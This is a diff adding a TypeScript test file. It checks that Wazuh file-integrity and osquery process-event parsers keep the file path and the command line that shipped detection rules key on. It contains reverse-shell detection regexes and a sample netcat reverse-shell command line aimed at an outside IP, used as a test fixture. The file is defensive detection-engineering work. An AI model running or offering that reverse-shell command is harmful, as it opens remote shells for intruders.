@@ -1,0 +1,180 @@
+/**
+ * A parser must keep the field the detection actually keys on.
+ *
+ * The rule-vocabulary audit reports ~135 shipped rules that match a raw log line
+ * but not the parsed one, and EVERY one of them is blocked on `message.regex`.
+ * That is a single structural cause, not a pile of separate bugs: the parser
+ * rewrites `message` into a normalized summary and the rule keys on vocabulary
+ * that rewrite removed. This file pins the cases fixed so far.
+ *
+ * WAZUH FIM. rule.description for a file-integrity alert is generic —
+ * "Integrity checksum changed." — and the path lives in syscheck.path, which
+ * parseWazuh read for user/action and then dropped. Four shipped detections key
+ * on that path, so file-integrity monitoring of /etc/passwd, /etc/shadow and
+ * /etc/sudoers was in the rule list and structurally incapable of firing.
+ *
+ * OSQUERY process_events. parseOsqueryJson resolved `cols.path || cols.cmdline`,
+ * so the command line was reported only when the path was ABSENT — and
+ * process_events almost always carries the path. The arguments are the whole
+ * detection: /usr/bin/nc is a utility on most hosts, `nc -e /bin/bash <ip> 4444`
+ * is a reverse shell. Three shipped reverse-shell rules could not fire.
+ *
+ * Coverage on paper is worse than no rule, because a missing rule gets noticed.
+ *
+ * WHAT THIS ASSERTS. Not the wording of any message — the property that made the
+ * defects matter: the shipped rule regexes match the PARSED record, which is the
+ * only form the detection engine ever sees. A reformat still passes; a
+ * regression that stops satisfying the rules does not.
+ *
+ * Every fix here is checked against its NEAR MISS, because making a dropped
+ * field visible is exactly how a latent over-broad rule becomes a live false
+ * positive. A benign file change must not match the /etc/passwd rules, and a
+ * benign execution must not match the reverse-shell rules.
+ */
+
+import { parseLogLine } from "../server/logParsers";
+
+let passed = 0;
+let failed = 0;
+const fails: string[] = [];
+function ok(cond: boolean, label: string): void {
+  if (cond) { passed++; console.log(`  ✅ ${label}`); }
+  else { failed++; fails.push(label); console.log(`  ❌ ${label}`); }
+}
+
+/** The shipped rule bodies these four detections use, verbatim. */
+const RULES: Array<{ name: string; re: RegExp }> = [
+  { name: "/etc/passwd or /etc/shadow Modified",           re: /(\/etc\/passwd|\/etc\/shadow|\/etc\/sudoers)/i },
+  { name: "Linux /etc/passwd Modification",                re: /(\/etc\/passwd|\/etc\/shadow|\/etc\/sudoers|useradd|usermod)/i },
+  { name: "Linux /etc/passwd or /etc/shadow Modification", re: /(\/etc\/passwd|\/etc\/shadow|\/etc\/sudoers)/i },
+  { name: "Path Traversal Attack",                         re: /(\.\.\/\.\.\/|%2e%2e%2f|\/etc\/(passwd|shadow))/i },
+];
+
+function fimLine(path: string, event = "modified"): string {
+  return JSON.stringify({
+    timestamp: "2026-06-30T12:05:44.900+0000",
+    rule: { level: 7, description: "Integrity checksum changed.", id: "550", groups: ["ossec", "syscheck"] },
+    agent: { id: "008", name: "db-primary", ip: "10.0.5.10" },
+    syscheck: { path, event, sha256_after: "9b74c9897bac770ffc029102a200c5de2a3d4e5f60718293a4b5c6d7e8f90112", uname_after: "root" },
+  });
+}
+
+async function main(): Promise<void> {
+  console.log("\n═══════════════════════════════════════════════════════════");
+  console.log("  Parsers must keep the field the detection actually keys on");
+  console.log("═══════════════════════════════════════════════════════════");
+
+  const parsed: any = parseLogLine(fimLine("/etc/passwd"));
+  ok(!!parsed, "the wazuh FIM record parses at all");
+  if (!parsed) { report(); return; }
+
+  ok(String(parsed.parserUsed) === "wazuh", `it is claimed by the wazuh parser (got '${parsed.parserUsed}')`);
+
+  const msg = String(parsed.message ?? "");
+  console.log(`\n  parsed message: ${msg}\n`);
+
+  // The defect, stated as the engine sees it.
+  for (const r of RULES) {
+    ok(r.re.test(msg), `rule "${r.name}" matches the PARSED message — it could not before, so this detection was inert`);
+  }
+
+  // The generic prefix other rules, fixtures and saved searches already match on
+  // must survive: the path was APPENDED, not substituted.
+  ok(/^\[550\] Integrity checksum changed\./.test(msg),
+    "the original '[id] description' prefix is preserved, so nothing that matched before stops matching");
+
+  // The change verb and owner are diagnostic on their own — an analyst reading
+  // the alert should not need the raw payload to know what happened.
+  ok(/event=modified/.test(msg), "the change verb (added/modified/deleted) is stated");
+  ok(/owner=root/.test(msg), "the owning user is stated");
+
+  // ── Near miss: visibility must not manufacture false positives ─────────────
+  const benign: any = parseLogLine(fimLine("/var/lib/app/cache.dat"));
+  const benignMsg = String(benign?.message ?? "");
+  ok(/file=\/var\/lib\/app\/cache\.dat/.test(benignMsg), "a benign FIM event also names its file");
+  const wrongly = RULES.filter((r) => r.re.test(benignMsg)).map((r) => r.name);
+  ok(wrongly.length === 0,
+    `an ordinary file change does NOT match the /etc/passwd rules — otherwise this fix trades a blind spot for an alert storm${wrongly.length ? ` (matched: ${wrongly.join(", ")})` : ""}`);
+
+  // A record with no syscheck block at all must be untouched.
+  const nonFim: any = parseLogLine(JSON.stringify({
+    timestamp: "2026-06-30T12:05:44.900+0000",
+    rule: { level: 3, description: "sshd: authentication success.", id: "5715" },
+    agent: { id: "008", name: "db-primary", ip: "10.0.5.10" },
+  }));
+  ok(String(nonFim?.message ?? "") === "[5715] sshd: authentication success.",
+    "a non-FIM wazuh alert is unchanged — no empty 'file=' noise appended");
+
+  // ── osquery process_events: the ARGUMENTS, not just the executable ─────────
+  //
+  // parseOsqueryJson resolved `cols.path || cols.cmdline`, so the command line
+  // was reported only when the path was absent — and process_events almost
+  // always carries the path, so it was never reported. The distinction is the
+  // whole detection: /usr/bin/nc is a utility on most hosts; `nc -e /bin/bash
+  // <ip> 4444` is a reverse shell. Three shipped rules key on the arguments and
+  // could not fire on any osquery process event.
+  const OSQ_RULES: Array<{ name: string; re: RegExp }> = [
+    { name: "Reverse Shell Detection",          re: /(nc\s+(-\w+\s+)*-e\b|\/bin\/(ba)?sh\s+-i|bash\s+-i\s*>&|\/dev\/tcp\/)/i },
+    { name: "Reverse Shell Detected on Linux",  re: /(nc\b.*-e\b.*\/bin\/(ba)?sh|bash\s+-i|\/dev\/tcp\/)/i },
+    { name: "Reverse Shell via Netcat",         re: /\bnc\b[^\n]*\s-e\s/i },
+  ];
+  const osqShell: any = parseLogLine(JSON.stringify({
+    name: "process_events", hostIdentifier: "uptycs-linux-05", action: "added",
+    columns: { pid: "9921", path: "/usr/bin/nc", cmdline: "nc -e /bin/bash 185.220.101.7 4444", uid: "0", username: "root" },
+  }));
+  const osqMsg = String(osqShell?.message ?? "");
+  console.log(`\n  osquery message: ${osqMsg}\n`);
+  ok(/path=\/usr\/bin\/nc/.test(osqMsg), "osquery still reports the executable path");
+  for (const r of OSQ_RULES) {
+    ok(r.re.test(osqMsg), `rule "${r.name}" matches the PARSED osquery event — the arguments were dropped before`);
+  }
+
+  // Near miss again: a benign execution must not gain a reverse-shell match, and
+  // must not carry a redundant cmd= identical to path=.
+  const osqBenign: any = parseLogLine(JSON.stringify({
+    name: "process_events", hostIdentifier: "h1", action: "added",
+    columns: { pid: "1", path: "/usr/bin/ls", cmdline: "/usr/bin/ls", username: "joe" },
+  }));
+  const benignOsq = String(osqBenign?.message ?? "");
+  ok(!/cmd=/.test(benignOsq), "a command line identical to the path adds no duplicate cmd= field");
+  const osqWrong = OSQ_RULES.filter((r) => r.re.test(benignOsq)).map((r) => r.name);
+  ok(osqWrong.length === 0,
+    `a benign execution does NOT match the reverse-shell rules${osqWrong.length ? ` (matched: ${osqWrong.join(", ")})` : ""}`);
+
+  // A command line is attacker-controlled, and this string is fed to ~1750 rule
+  // regexes on the hot path, so cmd= is capped.
+  //
+  // The length here is deliberate. A genuinely huge value (5 KB) never reaches
+  // this parser at all — an upstream guard classifies the line as
+  // `raw-oversized-token` and passes the original text through untouched, so
+  // asserting the cap with one would be testing a parser that never ran. 600
+  // characters is long enough to exercise the cap and short enough to reach the
+  // code under test.
+  const longArg = "B".repeat(600);
+  const osqLong: any = parseLogLine(JSON.stringify({
+    name: "process_events", hostIdentifier: "h1", action: "added",
+    columns: { pid: "2", path: "/usr/bin/nc", cmdline: `nc ${longArg}`, username: "joe" },
+  }));
+  ok(String(osqLong?.parserUsed ?? "") === "osquery",
+    `the 600-char case does reach the osquery parser (got '${osqLong?.parserUsed}')`);
+  const cmdField = /cmd=(.*)$/.exec(String(osqLong?.message ?? ""))?.[1] ?? "";
+  ok(cmdField.length > 0 && cmdField.length <= 300,
+    `a long command line is capped at 300 chars (cmd= field is ${cmdField.length})`);
+
+  report();
+}
+
+function report(): void {
+  console.log("\n═══════════════════════════════════════════════════");
+  console.log(`  Parser detection-subject: ${passed} passed, ${failed} failed`);
+  console.log("═══════════════════════════════════════════════════");
+  if (failed > 0) {
+    console.log("\nFailures:\n  - " + fails.join("\n  - "));
+    console.log("\nA FIM alert that does not name the file cannot drive a file-based");
+    console.log("detection, however many such rules are shipped.");
+    process.exit(1);
+  }
+  console.log("\n✅ the subject of each detection reaches the rules that need it.");
+}
+
+main().then(() => process.exit(0)).catch((e) => { console.error(e); process.exit(1); });
